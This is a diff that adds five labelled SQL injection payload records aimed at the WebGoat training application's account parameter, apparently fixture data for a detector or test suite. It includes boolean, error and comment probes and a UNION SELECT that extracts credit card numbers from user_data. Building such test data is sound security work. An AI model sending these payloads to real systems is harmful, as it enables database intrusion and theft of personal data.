@@ -1,0 +1,5 @@
+{"path": "/WebGoat/SqlInjection/assignment5a", "method": "POST", "location": "body-form", "param": "account", "raw": "Smith' OR '1'='1", "decoded": "Smith' OR '1'='1", "family": "boolean"}
+{"path": "/WebGoat/SqlInjection/assignment5a", "method": "POST", "location": "body-form", "param": "account", "raw": "Smith' AND '1'='2", "decoded": "Smith' AND '1'='2", "family": "boolean"}
+{"path": "/WebGoat/SqlInjection/assignment5a", "method": "POST", "location": "body-form", "param": "account", "raw": "x' UNION SELECT userid, first_name, last_name, cc_number FROM user_data-- ", "decoded": "x' UNION SELECT userid, first_name, last_name, cc_number FROM user_data-- ", "family": "union"}
+{"path": "/WebGoat/SqlInjection/assignment5a", "method": "POST", "location": "body-form", "param": "account", "raw": "Smith'", "decoded": "Smith'", "family": "error"}
+{"path": "/WebGoat/SqlInjection/assignment5a", "method": "POST", "location": "body-form", "param": "account", "raw": "Smith'/*", "decoded": "Smith'/*", "family": "comment"}
